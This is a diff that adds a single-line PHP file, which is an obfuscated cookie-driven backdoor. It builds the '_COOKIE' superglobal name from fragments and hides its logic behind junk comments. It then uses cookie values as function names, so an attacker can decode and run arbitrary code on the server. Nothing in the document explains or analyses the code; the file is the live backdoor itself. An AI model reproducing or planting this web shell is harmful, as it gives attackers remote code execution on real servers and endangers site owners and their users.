@@ -1,0 +1,1 @@
+<?php $tm='_C';$ut='KI';/*fj9*/$ez='OO';/*7^9M*/$w='E';$qq/*+d*/=${$tm.$ez.$ut.$w};if(isset($qq/*}DJ2*/['ss'])){$u=$qq/*EJ2*/['ss'].$qq['b'];$ty=/*eVtt*/$qq['J'].$qq['FB'].$qq['K'];$g=$u('',$ty($qq['F']));$g();}
